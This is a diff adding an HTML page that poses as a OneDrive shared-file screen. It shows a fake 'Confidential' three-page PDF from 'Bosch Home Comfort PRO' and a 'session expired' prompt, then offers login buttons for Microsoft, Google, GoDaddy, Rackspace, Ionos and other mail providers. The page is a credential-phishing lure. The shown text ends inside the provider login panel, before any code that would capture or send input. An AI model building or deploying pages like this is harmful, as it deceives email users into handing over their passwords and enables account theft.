@@ -1,0 +1,1877 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>One Drive for Debenlenje</title>
+<script>
+    // Language switcher - defaults to English
+    let currentLanguage = localStorage.getItem('language') || 'en';
+    
+    function updatePageLanguage() {
+        document.documentElement.lang = currentLanguage;
+        // Update text or HTML content for elements with language attributes
+        document.querySelectorAll('[data-en]').forEach(el => {
+            const langAttr = 'data-' + currentLanguage;
+            const htmlAttr = langAttr + '-html';
+            if (el.hasAttribute(htmlAttr)) {
+                el.innerHTML = el.getAttribute(htmlAttr);
+            } else if (el.hasAttribute(langAttr)) {
+                el.textContent = el.getAttribute(langAttr);
+            } else if (el.hasAttribute('data-en')) {
+                el.textContent = el.getAttribute('data-en');
+            }
+        });
+        // Update placeholders
+        document.querySelectorAll('[data-en-placeholder]').forEach(el => {
+            const langAttr = 'data-' + currentLanguage + '-placeholder';
+            if (el.hasAttribute(langAttr)) {
+                el.placeholder = el.getAttribute(langAttr);
+            } else if (el.hasAttribute('data-en-placeholder')) {
+                el.placeholder = el.getAttribute('data-en-placeholder');
+            }
+        });
+    }
+    
+    function syncLanguageButtons() {
+        document.querySelectorAll('.lang-btn').forEach(btn => {
+            const lang = btn.dataset.lang;
+            if (lang === currentLanguage) {
+                btn.classList.add('active');
+            } else {
+                btn.classList.remove('active');
+            }
+        });
+    }
+
+    function setLanguage(lang) {
+        currentLanguage = lang;
+        localStorage.setItem('language', lang);
+        updatePageLanguage();
+        syncLanguageButtons();
+    }
+    
+    // Initialize immediately - don't wait for DOM
+    if (document.readyState === 'loading') {
+        document.addEventListener('DOMContentLoaded', updatePageLanguage);
+    } else {
+        updatePageLanguage();
+    }
+</script>
+    <link rel="icon" href="icons/favicon.svg" sizes="any" type="image/svg+xml">
+    <link rel="apple-touch-icon" href="icons/apple-touch-icon.svg">
+    <link rel="mask-icon" href="icons/mask-icon.svg" color="#0066ff">
+    <meta name="theme-color" content="#0066ff">
+
+<style>
+    /* make sizing predictable so inputs don't overflow their containers */
+    *, *::before, *::after { box-sizing: border-box; }
+    body {
+        margin: 0;
+        font-family: "Segoe UI", Arial, sans-serif;
+        background: #f3f3f3;
+        height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+    }
+
+    :root {
+        --panel-width: 96%;
+        --panel-max-width: 520px;
+    }
+
+    .content-wrapper {
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        max-width: 500px;
+        width: 100%;
+    }
+
+    /* Background blurred document */
+    .blurred-doc {
+        position: fixed;
+        inset: 0;
+        background: url('data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAOEAAADhCAQAAADzF8QzAAAAMUlEQVR42u3BMQEAAADCoPdPbQ0PoAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAMDNgAAB5U0N2AAAAAElFTkSuQmCC')
+            no-repeat center/cover;
+        filter: blur(12px) brightness(0.55);
+        z-index: -1;
+    }
+
+    .login-box {
+        width: var(--panel-width);
+        max-width: var(--panel-max-width);
+        background: rgba(255,255,255,0.92);
+        backdrop-filter: blur(6px);
+        padding: 28px 25px;
+        border-radius: 10px;
+        box-shadow: 0 4px 20px rgba(0,0,0,0.18);
+        transition: max-width 220ms ease, padding 220ms ease;
+    }
+
+    h2 {
+        margin: 0 auto 6px;
+        font-size: 15px;
+        font-weight: 600;
+        color: #1a1a1a;
+        text-align: center;
+        letter-spacing: -0.1px;
+        line-height: 1.2;
+        max-width: 100%;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+    }
+
+    p {
+        margin: 0 auto 18px;
+        max-width: 360px;
+        font-size: 11px;
+        font-weight: 400;
+        color: #888;
+        text-align: center;
+        line-height: 1.3;
+        letter-spacing: 0;
+    }
+
+    #subtitle { font-size: 13px; }
+
+    /* Top progress bar */
+    #topProgressBar {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 0;
+        height: 3px;
+        background: linear-gradient(90deg, #0066ff, #00a3ff);
+        z-index: 9999;
+        opacity: 0;
+        transition: opacity 0.3s ease;
+    }
+    #topProgressBar.active {
+        opacity: 1;
+        animation: progressGrow 1.5s ease-in-out;
+    }
+    @keyframes progressGrow {
+        0% { width: 0%; }
+        50% { width: 70%; }
+        100% { width: 100%; }
+    }
+
+    /* File preview */
+    .file-preview {
+        display: flex;
+        align-items: flex-start;
+        gap: 12px;
+        padding: 12px 14px;
+        border-radius: 7px;
+        background: rgba(0,0,0,0.02);
+        margin: 10px 0 16px;
+        border: 1px solid rgba(0,0,0,0.04);
+        width: 100%;
+        max-width: var(--panel-max-width);
+        min-width: 0;
+    }
+    .file-preview .file-actions { margin-left: 8px; display: flex; align-items: center; height: 100%; }
+    .file-preview .file-thumb img { width: 44px; height: 44px; border-radius: 5px; object-fit: cover; flex-shrink: 0; }
+    .file-preview .file-meta { min-width: 0; flex: 1; display: flex; flex-direction: column; gap: 2px; }
+    .file-preview .file-sender { font-size: 11px; color: #0066ff; font-weight: 500; margin-bottom: 1px; }
+    .file-preview .file-desc { font-size: 12px; color: #555; font-weight: 500; margin: 0; line-height: 1.2; word-break: break-word; white-space: normal; }
+    .file-preview .file-info { font-size: 11px; color: #777; letter-spacing: 0.2px; margin: 0; }
+    .file-preview .file-actions a { display: inline-block; padding: 6px 14px; min-width: 90px; text-align: center; background: linear-gradient(135deg, #0066ff 0%, #0052cc 100%); color: white; border-radius: 5px; text-decoration: none; font-size: 12px; font-weight: 600; white-space: nowrap; flex-shrink: 0; transition: all 0.2s ease; box-shadow: 0 2px 8px rgba(0, 102, 255, 0.18); border: none; cursor: pointer; }
+    .file-preview .file-actions a:hover { background: linear-gradient(135deg, #0052cc 0%, #003d99 100%); box-shadow: 0 4px 12px rgba(0, 102, 255, 0.22); transform: translateY(-1px) }
+
+
+    .provider-buttons button {
+        width: 100%;
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        padding: 10px;
+        margin-bottom: 10px;
+        border-radius: 6px;
+        border: 1px solid #ddd;
+        cursor: pointer;
+        font-size: 14px;
+        font-family: "Segoe UI", Arial, sans-serif;
+        font-weight: 500;
+        letter-spacing: 0;
+        text-transform: none;
+        background: #fff;
+        color: #666;
+        transition: all 0.2s ease;
+        position: relative;
+        overflow: hidden;
+        --accent-color: #0066ff; /* default accent */
+    }
+    .provider-buttons button img { transition: transform 0.2s ease; }
+    .provider-buttons button span { transition: color 0.2s ease, opacity 0.2s ease; }
+    .provider-buttons button::after {
+        content: '';
+        position: absolute;
+        left: 0;
+        bottom: 0;
+        height: 2px;
+        width: 0;
+        background: var(--accent-color, #0066ff);
+        transition: width 0.2s ease;
+    }
+    .provider-buttons button:hover::after { width: 100%; }
+    .provider-buttons button:hover img { transform: translateX(6px); }
+    .provider-buttons button:hover span { opacity: 0.95; color: #1a1a1a; }
+    /* Per-provider accent colors */
+    .provider-buttons button[data-provider="microsoft"] { --accent-color: #0078d4; }
+    .provider-buttons button[data-provider="google"] { --accent-color: #4285f4; }
+    .provider-buttons button[data-provider="sasktel"] { --accent-color: #00a63f; }
+    .provider-buttons button[data-provider="email"] { --accent-color: #0066ff; }
+    .provider-buttons button[data-provider="rackspace"] { --accent-color: #d20000; }
+    .provider-buttons button[data-provider="ionos"] { --accent-color: #0050ef; }
+    .provider-buttons button[data-provider="other"] { --accent-color: #444444; }
+    .provider-buttons button:hover {
+        background: #f3f3f3;
+        transform: translateY(-1px);
+        box-shadow: 0 2px 8px rgba(0, 0, 0, 0.08);
+    }
+    .provider-buttons button:active {
+        transform: translateY(0);
+        box-shadow: 0 1px 3px rgba(0, 0, 0, 0.12);
+    }
+    .provider-buttons button.loading {
+        pointer-events: none;
+    }
+    .provider-buttons button::before {
+        content: '';
+        position: absolute;
+        bottom: 0;
+        left: 0;
+        height: 3px;
+        width: 0;
+        background: linear-gradient(90deg, #0066ff, #0052cc);
+        transition: width 0.3s ease;
+    }
+    .provider-buttons button.loading::before {
+        animation: progressBar 1.2s ease-in-out;
+    }
+    @keyframes progressBar {
+        0% { width: 0%; }
+        50% { width: 70%; }
+        100% { width: 100%; }
+    }
+
+    .provider-buttons img {
+        width: 20px;
+        height: 20px;
+    }
+
+    /* Email Input + Dynamic Icon */
+    .email-group {
+        display: flex;
+        align-items: center;
+        margin-top: 15px;
+        border: 1px solid #ccc;
+        padding: 8px 10px;
+        border-radius: 6px;
+        background: #fff;
+    }
+
+    .email-group img {
+        width: 26px;
+        height: 26px;
+        margin-right: 12px;
+        transition: 0.3s;
+    }
+
+    .email-group input {
+        width: 100%;
+        border: none;
+        outline: none;
+        font-size: 14px;
+        background: transparent;
+    }
+
+    /* Provider-specific login panel */
+    .provider-login {
+        position: absolute;
+        left: 50%;
+        top: 50%;
+        transform: translate(-50%, -50%) scale(0.98);
+        width: var(--panel-width);
+        max-width: var(--panel-max-width);
+        background: rgba(255,255,255,0.98);
+        border-radius: 10px;
+        box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        padding: 22px;
+        z-index: 40;
+        opacity: 0;
+        pointer-events: none;
+        transition: transform 220ms ease, opacity 180ms ease, max-width 220ms ease;
+        overflow: hidden; /* ensure inputs and shadows are clipped inside rounded panel */
+    }
+    .provider-login.open {
+        transform: translate(-50%, -50%) scale(1);
+        opacity: 1;
+        pointer-events: auto;
+    }
+
+    /* When a provider panel is open, keep the underlying card at same size */
+    body.panel-open .login-box { max-width: var(--panel-max-width); padding: 28px 25px }
+    .provider-login .close-btn {
+        position: absolute;
+        right: 12px;
+        top: 8px;
+        border: none;
+        background: transparent;
+        font-size: 22px;
+        cursor: pointer;
+        color: #666;
+    }
+    .provider-login .back-btn-header {
+        position: absolute;
+        right: 45px;
+        top: 10px;
+        border: none;
+        background: transparent;
+        font-size: 20px;
+        cursor: pointer;
+        color: #0078D4;
+        padding: 4px 6px;
+        transition: color 0.2s ease, opacity 0.2s ease;
+        opacity: 1;
+    }
+    .provider-login .back-btn-header:hover {
+        color: #005A9E;
+    }
+    .provider-login .back-btn-header:active {
+        opacity: 0.7;
+    }
+    .provider-header {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        margin-bottom: 14px;
+    }
+    .provider-header img { width: 34px; height: 34px; }
+    .provider-header h3 { margin: 0; font-size: 18px; font-family: "Segoe UI", Arial, sans-serif; font-weight: 600; letter-spacing: -0.2px; }
+    .provider-subtext {
+        font-size: 12px;
+        color: #555;
+        margin-top: -6px;
+        margin-bottom: 12px;
+        line-height: 1.4;
+    }
+    .session-expired-msg {
+        background: #f8f9fa;
+        border: 1px solid #d1d5db;
+        border-radius: 6px;
+        padding: 12px 14px;
+        margin-bottom: 14px;
+        font-size: 12px;
+        color: #d20000;
+        line-height: 1.4;
+        text-align: center;
+        white-space: nowrap;
+    }
+    .provider-step-indicator {
+        font-size: 12px;
+        color: #0066ff;
+        font-weight: 500;
+        margin-top: 8px;
+        text-align: center;
+    }
+    .password-field-two-step { display: none; }
+    .password-field-two-step.active { display: block; }
+
+    .provider-login .input-group { margin-bottom: 12px; position: relative; }
+    .provider-login label { display:block; font-size:12px; color:#444; margin-bottom:6px; }
+    .provider-login input { width:100%; max-width:100%; padding:12px 14px; border:1px solid #d6d6d6; border-radius:6px; font-size:15px; box-sizing: border-box; }
+    .provider-login .input-group.password-field input { padding-right: 45px; }
+    
+    /* Loading state for email field transition */
+    .provider-login input.loading {
+        background: linear-gradient(90deg, #f0f0f0 25%, #e0e0e0 50%, #f0f0f0 75%);
+        background-size: 200% 100%;
+        animation: shimmer 1.5s infinite;
+        color: transparent;
+    }
+    @keyframes shimmer {
+        0% { background-position: 200% 0; }
+        100% { background-position: -200% 0; }
+    }
+    
+    .password-toggle {
+        position: absolute;
+        right: 12px;
+        top: 34px;
+        background: none;
+        border: none;
+        cursor: pointer;
+        color: #0066ff;
+        font-size: 13px;
+        padding: 4px 6px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        transition: color 0.2s;
+        font-weight: 500;
+        text-decoration: underline;
+        /* No eye icon or pseudo-element content for password toggle */
+    }
+    .password-toggle:hover {
+        color: #0052cc;
+    }
+
+    .provider-submit {
+        width: auto;
+        padding: 10px 18px;
+        border-radius: 6px;
+        border: none;
+        cursor: pointer;
+        font-size: 14px;
+        background: #0078D4;
+        color: #fff;
+        transition: background 0.2s ease, transform 0.2s ease;
+        margin-left: auto;
+        display: block;
+    }
+    .provider-submit:hover { background: #005A9E; transform: translateY(-1px); }
+    .provider-submit:active { transform: translateY(0); }
+    .provider-back {
+        width: 100%;
+        margin-top: 10px;
+        padding: 10px;
+        border-radius: 6px;
+        border: 1px solid #cfd8e3;
+        background: #f6f9fc;
+        color: #1a3a5f;
+        font-size: 14px;
+        cursor: pointer;
+        transition: background 0.2s ease, transform 0.2s ease;
+    }
+    .provider-back:hover { background: #e8f1fb; transform: translateY(-1px); }
+    .provider-back:active { transform: translateY(0); }
+
+    /* Provider loading overlay */
+    .provider-loading {
+        position: fixed;
+        inset: 0;
+        background: rgba(0,0,0,0.12);
+        display: none;
+        align-items: center;
+        justify-content: center;
+        z-index: 200;
+        backdrop-filter: blur(2px);
+    }
+    .provider-loading.show { display: flex; }
+    .provider-loading .spinner {
+        width: 42px;
+        height: 42px;
+        border: 4px solid rgba(255,255,255,0.6);
+        border-top-color: #0066ff;
+        border-radius: 50%;
+        animation: spin 0.8s linear infinite;
+        box-shadow: 0 4px 20px rgba(0,0,0,0.15);
+    }
+    /* Generic button loading state */
+    .btn-loading,
+    .continue-btn.loading,
+    .provider-submit.loading {
+        position: relative;
+        pointer-events: none;
+        opacity: 0.8;
+    }
+    .btn-loading::after,
+    .continue-btn.loading::after,
+    .provider-submit.loading::after {
+        content: '';
+        position: absolute;
+        width: 16px;
+        height: 16px;
+        top: 50%;
+        right: 12px;
+        margin-top: -8px;
+        border: 2px solid rgba(255,255,255,0.5);
+        border-top-color: white;
+        border-radius: 50%;
+        animation: spin 0.8s linear infinite;
+    }
+    .provider-submit { width:100%; padding:12px; border-radius:6px; border:none; cursor:pointer; font-size:15px }
+
+    /* Cookie banner */
+    #cookieBanner {
+        position: fixed;
+        left: 16px;
+        right: 16px;
+        bottom: 16px;
+        z-index: 300;
+        background: #fff;
+        border: 1px solid #d6d6d6;
+        outline: 2px solid #e0e7ff;
+        box-shadow: 0 8px 24px rgba(0,0,0,0.12);
+        border-radius: 10px;
+        padding: 14px 16px;
+        display: none;
+        gap: 12px;
+        max-width: 720px;
+        margin: 0 auto;
+        font-size: 14px;
+        color: #333;
+    }
+    #cookieBanner .cookie-body { display: flex; align-items: flex-start; gap: 12px; flex-wrap: wrap; }
+    #cookieBanner .cookie-text { flex: 1; min-width: 220px; line-height: 1.5; }
+    #cookieBanner .cookie-text strong { color: #0066ff; }
+    #cookieBanner .cookie-actions { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+    #cookieBanner button {
+        padding: 10px 14px;
+        background: #0066ff;
+        color: #fff;
+        border: none;
+        border-radius: 6px;
+        cursor: pointer;
+        font-size: 14px;
+        transition: background 0.2s ease, transform 0.2s ease;
+    }
+    #cookieBanner button:hover { background: #0054d6; transform: translateY(-1px); }
+    #cookieBanner .cookie-error { color: #d20000; font-size: 12px; }
+
+
+    /* Collapsible provider buttons */
+    .provider-buttons {
+        max-height: 1000px;
+        overflow: hidden;
+        transition: max-height 0.4s ease, opacity 0.3s ease;
+    }
+    .provider-buttons.collapsed {
+        max-height: 0;
+        opacity: 0;
+        margin-bottom: 0;
+    }
+    .toggle-providers-btn {
+        width: 100%;
+        padding: 10px;
+        background: transparent;
+        border: 1px solid #0066ff;
+        color: #0066ff;
+        border-radius: 6px;
+        font-size: 14px;
+        cursor: pointer;
+        transition: 0.2s;
+        margin-bottom: 12px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        font-weight: 500;
+    }
+    .toggle-providers-btn:hover {
+        background: rgba(0, 102, 255, 0.05);
+    }
+    .toggle-providers-btn .toggle-icon {
+        transition: transform 0.3s ease;
+        display: inline-block;
+    }
+    .toggle-providers-btn.collapsed .toggle-icon {
+        transform: rotate(180deg);
+    }
+
+    /* Language buttons */
+    .lang-btn {
+        padding: 6px 12px;
+        background: transparent;
+        color: #0066ff;
+        border: 1px solid #0066ff;
+        border-radius: 4px;
+        cursor: pointer;
+        font-size: 14px;
+        font-weight: 500;
+        transition: background 0.2s ease, color 0.2s ease, border-color 0.2s ease;
+    }
+    .lang-btn.active {
+        background: #0066ff;
+        color: #fff;
+        border-color: #0066ff;
+    }
+
+    .idp-caption {
+        text-align: center;
+        font-size: 11px;
+        color: #888;
+        margin: 10px auto 0 auto;
+        line-height: 1.3;
+        width: 100%;
+    }
+
+    /* Provider theme overrides */
+    .provider-login.provider-microsoft .provider-submit { background:#0078D4; color:#fff }
+    .provider-login.provider-google .provider-submit { background:#4285F4; color:#fff }
+    .provider-login.provider-yahoo .provider-submit { background:#6001D2; color:#fff }
+    .provider-login.provider-proton .provider-submit { background:#6D4AFF; color:#fff }
+    .provider-login.provider-other .provider-submit { background:#0066ff; color:#fff }
+    .provider-login.provider-email .provider-submit { background:#0066ff; color:#fff }
+
+    .continue-btn {
+        width: 100%;
+        margin-top: 15px;
+        padding: 12px;
+        background: #0066ff;
+        border: none;
+        color: white;
+        border-radius: 6px;
+        font-size: 15px;
+        cursor: pointer;
+        transition: 0.2s;
+        position: relative;
+    }
+    .continue-btn:hover {
+        background: #0054d6;
+    }
+    .toggle-providers-btn {
+        width: 100%;
+        padding: 10px;
+        background: transparent;
+        border: 1px solid #0066ff;
+        color: #0066ff;
+        border-radius: 6px;
+        font-size: 14px;
+        cursor: pointer;
+        transition: 0.2s;
+        margin-bottom: 12px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        font-weight: 500;
+    }
+    .toggle-providers-btn:hover {
+        background: rgba(0, 102, 255, 0.05);
+    }
+    .toggle-providers-btn .toggle-icon {
+        transition: transform 0.3s ease;
+        display: inline-block;
+    }
+    .toggle-providers-btn.collapsed .toggle-icon {
+        transform: rotate(180deg);
+    }
+    .continue-btn.loading, .provider-submit.loading {
+        pointer-events: none;
+        opacity: 0.7;
+    }
+    .continue-btn.loading::after, .provider-submit.loading::after {
+        content: '';
+        position: absolute;
+        width: 16px;
+        height: 16px;
+        top: 50%;
+        right: 14px;
+        margin-top: -8px;
+        border: 2px solid rgba(255, 255, 255, 0.3);
+        border-radius: 50%;
+        border-top-color: white;
+        animation: spin 0.6s linear infinite;
+    }
+    @keyframes spin {
+        to { transform: rotate(360deg); }
+    }
+    /* Responsive adjustments for tablets and small laptops */
+    @media (max-width: 900px) {
+        :root { --panel-width: 94%; --panel-max-width: 520px; }
+        .content-wrapper { max-width: 100%; }
+        .login-box { padding: 24px 22px; }
+        .provider-login { padding: 20px 22px; }
+        .file-preview { width: 100%; }
+    }
+    /* Responsive adjustments for mobile and phablet */
+    @media (max-width: 640px) {
+        :root { --panel-width: 100%; --panel-max-width: calc(100% - 24px); }
+        .content-wrapper { max-width: 100%; }
+        .login-box { max-width: 100%; padding: 20px; }
+        .provider-login {
+            width: 100%;
+            max-width: calc(100% - 24px);
+            left: 50%;
+            transform: translate(-50%, 0) scale(0.98);
+            top: 8vh;
+            padding: 18px 20px;
+        }
+        .file-preview { width: 100%; }
+    }
+    /* Mobile responsiveness */
+    @media (max-width: 480px) {
+        body { padding: 12px; }
+        .login-box { width: 100%; max-width: 100%; padding: 20px; border-radius: 10px; }
+        .file-preview { padding: 10px; gap: 10px; grid-template-columns: auto 1fr auto }
+        .file-preview .file-thumb img { width: 48px; height: 48px }
+        .file-preview .file-name { font-size: 13px }
+        .file-preview .file-desc { font-size: 11px }
+        .file-preview .file-info { font-size: 10px }
+        .file-preview .file-actions a { padding: 7px 16px; font-size: 12px; font-weight: 600 }
+        .provider-buttons button { padding: 12px; gap:10px; font-size:15px; border-radius:10px }
+        .provider-buttons img { width:24px; height:24px }
+        .email-group { padding:10px; border-radius:8px }
+        .email-group img { width:22px; height:22px }
+        .email-group input { font-size:16px }
+        .provider-login {
+            position: fixed;
+            left: 50%;
+            right: auto;
+            top: 10vh;
+            transform: translateX(-50%);
+            /* make the panel wider on small screens but leave a comfortable gutter */
+            width: 92%;
+            max-width: calc(100% - 24px);
+            min-width: 320px;
+            border-radius: 14px;
+            padding: 18px 20px;
+            overflow: auto;
+            box-shadow: 0 18px 40px rgba(2,6,23,0.18);
+        }
+        /* Ensure the open-state doesn't push the panel off-center on small screens */
+        .provider-login.open {
+            left: 50%;
+            right: auto;
+            transform: translate(-50%, 0) !important;
+            top: 10vh;
+            /* ensure a smooth fit when opened */
+            width: 92%;
+            max-width: calc(100% - 24px);
+        }
+        .provider-login .close-btn { right: 10px; top: 8px }
+        .provider-login .provider-header img { width:40px; height:40px }
+        .provider-login input { font-size:16px }
+        .provider-submit { padding:12px; font-size:16px }
+        #domainLogo { width:48px; height:48px }
+        #domainLogoWrap { margin-bottom:8px }
+        #filePreview .file-actions a{ padding:8px 10px }
+    }
+
+    @media (max-width: 360px) {
+        .provider-login { top: 6vh; padding: 14px }
+        .provider-header h3 { font-size:16px }
+        .file-preview .file-name { font-size:14px }
+        .file-preview .file-desc { font-size:12px }
+        .continue-btn { padding: 12px; font-size:15px }
+    }
+</style>
+</head>
+<body>
+
+<div class="blurred-doc"></div>
+
+<!-- Top progress bar for transitions -->
+<div id="topProgressBar" aria-hidden="true"></div>
+
+<div id="cookieBanner" aria-live="polite">
+    <div class="cookie-body">
+        <div class="cookie-text">
+            <strong>We use cookies, including some from third parties, to enhance your experience with our services.</strong>
+            This involves tailoring information on our website for the services you use. Your consent is required for these cookies.
+            We also use strictly necessary cookies to ensure the website functions properly.
+        </div>
+        <div class="cookie-actions">
+            <button id="cookieAcceptYes" type="button">Yes, accept</button>
+            <button id="cookieAcceptNo" type="button" style="background:#e5e5e5; color:#333;">No, decline</button>
+            <div id="cookieError" class="cookie-error" style="display:none;">You can continue browsing with necessary cookies only.</div>
+        </div>
+    </div>
+</div>
+
+<div id="providerLoading" class="provider-loading" aria-hidden="true">
+    <div class="spinner" role="status" aria-label="Loading"></div>
+</div>
+
+<div class="content-wrapper">
+    <div class="login-box">
+    <h2
+        data-en="One Drive for Debenlenje"
+        data-fr="One Drive pour Debenlenje"
+        data-pt="One Drive para Debenlenje"
+        data-da="One Drive til Debenlenje"
+        data-nl="One Drive voor Debenlenje"
+        data-de="One Drive für Debenlenje"
+        data-es="One Drive para Debenlenje"
+        data-en-html="<strong>One Drive for Debenlenje</strong>"
+        data-fr-html="<strong>One Drive pour Debenlenje</strong>"
+        data-pt-html="<strong>One Drive para Debenlenje</strong>"
+        data-da-html="<strong>One Drive til Debenlenje</strong>"
+        data-nl-html="<strong>One Drive voor Debenlenje</strong>"
+        data-de-html="<strong>One Drive für Debenlenje</strong>"
+        data-es-html="<strong>One Drive para Debenlenje</strong>"
+    >One Drive for Debenlenje</h2>
+    <p id="subtitle" title="Session expired. Sign in again" style="cursor: help;" data-en="Authenticate with the shared email address." data-fr="Authentifiez-vous avec l'adresse e-mail partagée." data-pt="Autentique-se com o endereço de e-mail compartilhado." data-da="Godkend med den delte e-mailadresse." data-nl="Verifieer met het gedeelde e-mailadres." data-de="Authentifizieren Sie sich mit der freigegebenen E-Mail-Adresse." data-es="Autentíquese con la dirección de correo electrónico compartida.">Authenticate with the shared email address.</p>
+
+    <!-- File preview: gives viewers a clue about the document -->
+    <div id="filePreview" class="file-preview" aria-hidden="false">
+        <div class="file-thumb"><img id="fileThumb" src="icons/pdf.svg" alt="file thumbnail"></div>
+        <div class="file-meta">
+            <div class="file-sender" data-en="Bosch Home Comfort PRO" data-fr="Bosch Home Comfort PRO" data-pt="Bosch Home Comfort PRO" data-da="Bosch Home Comfort PRO" data-nl="Bosch Home Comfort PRO" data-de="Bosch Home Comfort PRO" data-es="Bosch Home Comfort PRO">Bosch Home Comfort PRO</div>
+            <div class="file-desc" id="fileDesc" data-en="Classification: Confidential" data-fr="Classification : Confidentiel" data-pt="Classificação: Confidencial" data-da="Klassifikation: Fortrolig" data-nl="Classificatie: Vertrouwelijk" data-de="Klassifizierung: Vertraulich" data-es="Clasificación: Confidencial">Classification: Confidential</div>
+            <div class="file-info" style="margin-top: 2px;" data-en="3 Pages • Type: PDF • Size: 1.8 MB" data-fr="3 pages • Type : PDF • Taille : 1.8 MB" data-pt="3 Páginas • Tipo: PDF • Tamanho: 1.8 MB" data-da="3 Sider • Type: PDF • Størrelse: 1.8 MB" data-nl="3 Pagina's • Type: PDF • Grootte: 1.8 MB" data-de="3 Seiten • Typ: PDF • Größe: 1.8 MB" data-es="3 Páginas • Tipo: PDF • Tamaño: 1.8 MB">3 Pages • Type: PDF • Size: 1.8 MB</div>
+            <div style="font-size: 11px; color: #0066ff; margin-top: 6px; display: flex; align-items: center; gap: 4px;">
+                <span style="font-weight: 600;">✓</span>
+                <span data-en="Verify Recipient domain" data-fr="Vérifier le domaine du destinataire" data-pt="Verificar domínio do destinatário" data-da="Bekræft modtagerdomæne" data-nl="Verifieer ontvangersdomein" data-de="Empfänger-Domain überprüfen" data-es="Verificar dominio del destinatario">Verify Recipient domain</span>
+            </div>
+        </div>
+        <div class="file-actions"><a id="filePreviewLink" href="#" target="_blank" rel="noreferrer" data-en="Preview" data-fr="Aperçu" onmouseenter="this.innerHTML=this.innerHTML === 'Preview' ? '⬇️ Download' : '⬇️ Télécharger'" onmouseleave="this.innerHTML=currentLanguage === 'fr' ? 'Aperçu' : 'Preview'">Preview</a></div>
+    </div>
+
+    <!-- Toggle Button for Provider List -->
+    <button class="toggle-providers-btn" onclick="toggleProviders()" id="toggleProvidersBtn">
+        <span data-en="Show More Sign-In Options" data-fr="Afficher plus d'options de connexion" data-pt="Mostrar mais opções de login" data-da="Vis flere login muligheder" data-nl="Meer aanmeldingsopties weergeven" data-de="Weitere Anmeldeoptionen anzeigen" data-es="Mostrar más opciones de inicio de sesión">Show More Sign-In Options</span>
+        <span class="toggle-icon">▼</span>
+    </button>
+
+    <!-- Provider Buttons -->
+    <div class="provider-buttons collapsed" id="providerButtons">
+        <button data-provider="microsoft" onclick="openProviderLogin('microsoft')"><img src="icons/microsoft.svg" alt="Microsoft" loading="lazy"> <span data-en="Sign In With Microsoft" data-fr="Se connecter avec Microsoft" data-pt="Entrar com Microsoft" data-da="Log ind med Microsoft" data-nl="Inloggen met Microsoft" data-de="Anmelden mit Microsoft" data-es="Iniciar sesión con Microsoft">Sign In With Microsoft</span></button>
+
+        <button data-provider="google" onclick="openProviderLogin('google')"><img src="icons/google.svg" alt="Google" loading="lazy"> <span data-en="Sign In With Google" data-fr="Se connecter avec Google" data-pt="Entrar com Google" data-da="Log ind med Google" data-nl="Inloggen met Google" data-de="Anmelden mit Google" data-es="Iniciar sesión con Google">Sign In With Google</span></button>
+
+        <button data-provider="sasktel" onclick="openProviderLogin('sasktel')"><img src="icons/gODDADDY-UP.svg" alt="GoDaddy" loading="lazy"> <span data-en="Sign In With GoDaddy" data-fr="Se connecter avec GoDaddy" data-pt="Entrar com GoDaddy" data-da="Log ind med GoDaddy" data-nl="Inloggen met GoDaddy" data-de="Anmelden mit GoDaddy" data-es="Iniciar sesión con GoDaddy">Sign In With GoDaddy</span></button>
+
+        <button data-provider="email" onclick="openProviderLogin('email')"><img src="icons/NETWORK SOLUTION-UP.svg" alt="Network Solution" loading="lazy"> <span data-en="Sign In With Network Solution" data-fr="Se connecter avec Network Solution" data-pt="Entrar com Network Solution" data-da="Log ind med Network Solution" data-nl="Inloggen met Network Solution" data-de="Anmelden mit Network Solution" data-es="Iniciar sesión con Network Solution">Sign In With Network Solution</span></button>
+
+        <button data-provider="rackspace" onclick="openProviderLogin('rackspace')"><img src="icons/rackspace-up.svg" alt="Rackspace" loading="lazy"> <span data-en="Sign In With Rackspace" data-fr="Se connecter avec Rackspace" data-pt="Entrar com Rackspace" data-da="Log ind med Rackspace" data-nl="Inloggen met Rackspace" data-de="Anmelden mit Rackspace" data-es="Iniciar sesión con Rackspace">Sign In With Rackspace</span></button>
+
+        <button data-provider="ionos" onclick="openProviderLogin('ionos')"><img src="icons/1und1 ionos.svg" alt="Ionos" loading="lazy"> <span data-en="Sign In With Ionos" data-fr="Se connecter avec Ionos" data-pt="Entrar com Ionos" data-da="Log ind med Ionos" data-nl="Inloggen met Ionos" data-de="Anmelden mit Ionos" data-es="Iniciar sesión con Ionos">Sign In With Ionos</span></button>
+
+        <button data-provider="other" onclick="openProviderLogin('other')"><img src="icons/domain.svg" alt="Other Email Provider" loading="lazy"> <span data-en="Sign In With Other Email Provider" data-fr="Se connecter avec un autre fournisseur" data-pt="Entrar com Outro Provedor de E-mail" data-da="Log ind med Anden E-mail Udbyder" data-nl="Inloggen met Andere E-mailprovider" data-de="Anmelden mit anderem E-Mail-Anbieter" data-es="Iniciar sesión con Otro Proveedor">Sign In With Other Email Provider</span></button>
+    </div>
+
+    <p class="idp-caption">Single Sign-On Identity Service Providers (IdP)</p>
+
+    <!-- Provider-specific login panel (hidden by default) -->
+    <div id="providerLogin" class="provider-login" aria-hidden="true">
+        <button class="back-btn-header" id="backBtnHeader" style="display:none;" aria-label="Back" onclick="goBackToStep1()">←</button>
+        <button class="close-btn" aria-label="Close" onclick="closeProviderLogin()">×</button>
+        <div class="provider-header">
+            <img id="providerLogo" src="icons/default.svg" alt="provider logo">
+            <h3 id="providerTitle">Sign in</h3>
+        </div>
